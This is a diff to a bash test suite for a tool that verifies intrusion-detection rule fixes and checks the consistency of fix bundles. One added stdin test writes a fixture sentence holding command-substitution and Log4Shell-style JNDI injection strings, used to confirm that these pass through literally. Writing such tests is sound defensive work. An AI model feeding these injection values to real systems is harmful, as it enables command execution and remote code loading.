@@ -191,6 +191,11 @@ run_case t1-alerts-reduced-one 2 '^VERDICT PARTIAL \(ALERTS_REDUCED\)$' '^PASS r
 FN=(--report-type false_negative --attack "lookups=$P/lookups.pcap" --expect-attack lookups=10 --reason "ten lookups in the trace")
 run_case t1-fn-missed 2 '^VERDICT PARTIAL \(EXPECT_NOT_MET\)$' '^FAIL recall +lookups: 4 -> 6 alert\(s\), expected >= 10 ' 'reason given: ten lookups in the trace' -- "${G[@]}" --original "$X/orig.xml" --fixed "$X/fnshort.xml" --fix-class logic "${FN[@]}" "${BEN[@]}"
 run_case t1-fn-met 0 '^VERDICT COMPLETE$' '^PASS recall +lookups: 4 -> 10 ' -- "${G[@]}" --original "$X/orig.xml" --fixed "$X/clean.xml" --fix-class logic "${FN[@]}" "${BEN[@]}"
+# an --expect-attack count at (not above) the original's does not reproduce a false_negative report
+run_case t1-fn-equal 2 '^VERDICT PARTIAL \(FN_NOT_REPRODUCED\)$' '^FAIL report-type +false_negative report: no attack trace has an --expect-attack above the original' -- "${G[@]}" --report-type false_negative --original "$X/orig.xml" --fixed "$X/clean.xml" --fix-class logic --attack "lookups=$P/lookups.pcap" --expect-attack lookups=4 --reason "the four the original sees" "${BEN[@]}"
+# an --expect-attack count at the original's count is met, not reduced: no ALERTS_REDUCED
+run_case t1-expect-equal 0 '^VERDICT COMPLETE$' '^PASS recall +guessing: 5 -> 5 ' -- "${G[@]}" --original "$X/orig.xml" --fixed "$X/clean.xml" --fix-class logic "${ATK[@]}" "${BEN[@]}" --expect-attack guessing=5 --reason "same five as the original"
+absent t1-expect-equal 'ALERTS_REDUCED'
 run_case t1-threshold-nobound 2 '^VERDICT PARTIAL \(THRESHOLD_UNBOUNDED\)$' '^FAIL threshold ' -- "${G[@]}" --original "$X/orig.xml" --fixed "$X/clean.xml" --fix-class threshold "${ATK[@]}" "${BEN[@]}"
 run_case t1-threshold-bound 0 '^VERDICT COMPLETE$' '^TRACE slow +boundary +2 +2$' '^PASS threshold .* slow ' -- "${G[@]}" --original "$X/orig.xml" --fixed "$X/clean.xml" --fix-class threshold "${ATK[@]}" "${BEN[@]}" --boundary-attack "slow=$P/slow.pcap"
 run_case t1-threshold-lost 2 '^VERDICT PARTIAL \(RECALL_LOSS, THRESHOLD_UNBOUNDED\)$' '^FAIL recall +slow: 2 -> 0 ' -- "${G[@]}" --original "$X/orig.xml" --fixed "$X/thr.xml" --fix-class threshold "${ATK[@]}" "${BEN[@]}" --boundary-attack "slow=$P/slow.pcap"
@@ -488,6 +493,10 @@ run_case ft-two-rules 2 '^FAIL AMBIGUOUS_REQUEST several rules named \(1, 44\)' 
 run_case ft-two-types 2 '^FAIL AMBIGUOUS_REQUEST the sentence reads as several kinds of complaint \(false_positive, false_negative\)' -- "${V[@]}" --from-text "rule 1 has false positives and missed an attack"
 run_case ft-no-write 0 '^none$' -- bash -c '"${@:2}" --from-text "please review the rule 96" --out "$1" >/dev/null 2>&1; [ -e "$1" ] || echo none' _ "$W/not-written.json" "${V[@]}"
 run_case ft-with-report 1 'takes no REPORT' -- "${V[@]}" "$W/inside.json" --from-text "$OWNER"
+# --from-text - reads the sentence from stdin: shell metacharacters pass through literally
+printf '%s' 'review and fix the rule 77, missed attack: $(uname -a) `id` ${jndi:ldap://x/a}' > "$T/sentence.txt"
+run_case ft-stdin 0 '^PASS from-text rule 77, type false_negative' -- bash -c '"$@" --from-text - --out "$0/stdin-report.json" < "$0/sentence.txt"' "$T" "${V[@]}"
+run_case ft-stdin-literal 0 '^literal$' -- python3 -c 'import json,sys; r=json.load(open(sys.argv[1])); t=open(sys.argv[2]).read(); print("literal" if r["report"]["text"]==t else "mismatch: %r" % r["report"]["text"])' "$T/stdin-report.json" "$T/sentence.txt"
 
 # --- T5: check_bundle.sh -----------------------------------------------------------------------
 # Every fixture string is assembled here, so this file never holds a shape the guard looks for.
@@ -540,8 +549,11 @@ mkguard() { # $1 bundle dir, $2 report type, $3 verdict line (empty = none)
 }
 mkdiff() { { echo 'PASS snapshot 3 check(s) in both snapshots'; echo 'PASS other    no alert line of any other rule changed'; [ -n "$2" ] && echo "$2"; } > "$1/regression-diff.txt"; }
 mkbundle() { # $1 name $2 rule id $3 report type $4 status $5 guard verdict $6 diff verdict
-  local b="$BV/$1"; mkdir -p "$b"
+  local b="$BV/$1"; mkdir -p "$b/rules"
   mkfeedback "$b" "$2" "$3"; mkreport "$b" "$2" "$4"; mkguard "$b" "$3" "$5"; mkdiff "$b" "$6"
+  # a COMPLETE/PARTIAL bundle: the fixed <id>.<name>.xml plus the superseded original
+  mkrule "$b/rules/$2.a.xml" "$2"; mkrule "$b/rules/$2.a.upstream.xml" "$2"
+  printf -- '- `rules/%s.a.upstream.xml` — the upstream original, superseded, kept for comparison\n' "$2" > "$b/README.md"
 }
 mkbundle ok-partial 1 false_positive PARTIAL 'VERDICT PARTIAL (KNOWN_EVASION)' 'VERDICT COMPLETE'
 mkbundle ok-conservative 1 false_positive PARTIAL 'VERDICT COMPLETE' 'VERDICT COMPLETE'
@@ -551,12 +563,12 @@ run_case review-overclaim 2 'status COMPLETE is better than the worst saved verd
 mkbundle bad-failverdict 1 false_positive PARTIAL 'VERDICT PARTIAL (KNOWN_EVASION)' 'VERDICT FAIL (OTHER_RULE_CHANGED)'
 run_case review-failverdict 2 'no VERDICT COMPLETE\|PARTIAL line \(found FAIL\)' '^RESULT INCONSISTENT' -- "${CB[@]}" "$BV/bad-failverdict"
 mkbundle bad-stale 1 false_positive PARTIAL 'VERDICT PARTIAL (KNOWN_EVASION)' 'VERDICT PARTIAL (RECALL_LOSS)'
-sed -i '' -e '/^GUARD recall_guard 2$/d' -e '/^PASS valgrind /d' "$BV/bad-stale/recall-guard.txt"
+sed -i.bak -e '/^GUARD recall_guard 2$/d' -e '/^PASS valgrind /d' "$BV/bad-stale/recall-guard.txt" && rm "$BV/bad-stale/recall-guard.txt.bak"
 run_case review-stale-guard 2 "no 'GUARD recall_guard 2' line" "no 'PASS valgrind' line" '^RESULT INCONSISTENT' -- "${CB[@]}" "$BV/bad-stale"
 mkbundle bad-noverdict 1 false_positive PARTIAL '' 'VERDICT COMPLETE'
 run_case review-missing-verdict 2 'no VERDICT COMPLETE\|PARTIAL line' '^RESULT INCONSISTENT' -- "${CB[@]}" "$BV/bad-noverdict"
 mkbundle bad-type 1 false_positive PARTIAL 'VERDICT PARTIAL (KNOWN_EVASION)' 'VERDICT COMPLETE'
-sed -i '' 's/report type false_positive/report type false_negative/' "$BV/bad-type/recall-guard.txt"
+sed -i.bak 's/report type false_positive/report type false_negative/' "$BV/bad-type/recall-guard.txt" && rm "$BV/bad-type/recall-guard.txt.bak"
 run_case review-type-mismatch 2 "guard ran as report type 'false_negative' but feedback.json reports 'false_positive'" '^RESULT INCONSISTENT' -- "${CB[@]}" "$BV/bad-type"
 WF="$BV/wontfix"; mkdir -p "$WF/rules"
 mkfeedback "$WF" 9 false_positive WONT_FIX; mkreport "$WF" 9 WONT_FIX
@@ -565,6 +577,30 @@ printf '%s\n' '# candidates' '## candidate original' 'guessing 5' '## candidate 
 run_case review-wontfix 0 '^RESULT CLEAN$' -- "${CB[@]}" "$WF"
 printf '%s\n' '- rules/9.idle.xml — the upstream original, superseded' >> "$WF/README.md"
 run_case review-wontfix-superseded 2 "a file says 'superseded'" '^RESULT INCONSISTENT' -- "${CB[@]}" "$WF"
+# a COMPLETE/PARTIAL bundle must mark its upstream original 'superseded'; the checker's own
+# earlier original.xml/fixed.xml wording described a layout the catalog builder never reads
+cp -R "$BV/ok-partial" "$BV/bad-nomarker" && rm "$BV/bad-nomarker/README.md"
+run_case review-missing-marker 2 "names .*upstream.xml 'superseded'" '^RESULT INCONSISTENT' -- "${CB[@]}" "$BV/bad-nomarker"
+cp -R "$BV/ok-partial" "$BV/bad-origlayout" && rm -rf "$BV/bad-origlayout/rules" && mkdir "$BV/bad-origlayout/rules"
+mkrule "$BV/bad-origlayout/rules/original.xml" 1; mkrule "$BV/bad-origlayout/rules/fixed.xml" 1
+run_case review-origlayout 2 'exactly one superseded original' '^RESULT INCONSISTENT' -- "${CB[@]}" "$BV/bad-origlayout"
+# WONT_FIX documents why no fix survived: a FAIL diff or an unproven guard is evidence, not dirt
+WF2="$BV/wontfix-faildiff"; mkdir -p "$WF2/rules"
+mkfeedback "$WF2" 9 false_positive WONT_FIX; mkreport "$WF2" 9 WONT_FIX
+mkrule "$WF2/rules/9.idle.xml" 9
+printf '%s\n' '# candidates' '## candidate original' 'guessing 5' '## candidate tune' 'guessing 4' > "$WF2/candidates.txt"
+mkdiff "$WF2" 'VERDICT FAIL (OTHER_RULE_CHANGED)'
+run_case review-wontfix-faildiff 0 '^RESULT CLEAN$' -- "${CB[@]}" "$WF2"
+WF3="$BV/wontfix-novg"; mkdir -p "$WF3/rules"
+mkfeedback "$WF3" 9 false_positive WONT_FIX; mkreport "$WF3" 9 WONT_FIX
+mkrule "$WF3/rules/9.idle.xml" 9
+printf '%s\n' '# candidates' '## candidate original' 'guessing 5' '## candidate tune' 'guessing 4' > "$WF3/candidates.txt"
+{ echo 'GUARD recall_guard 2'
+  echo '-- rule 9, fix class state, report type false_positive: alerts per trace (before = original rule, after = fixed rule)'
+  echo 'TRACE guessing                 attack          0      0'
+  echo 'VERDICT PARTIAL (FP_NOT_REPRODUCED)'
+} > "$WF3/recall-guard.txt"
+run_case review-wontfix-novg 0 '^RESULT CLEAN$' -- "${CB[@]}" "$WF3"
 
 # --- shared copy + syntax ----------------------------------------------------------------------
 # cyberlab_deps.sh is one file copied into every skill: a fix must land in every copy.
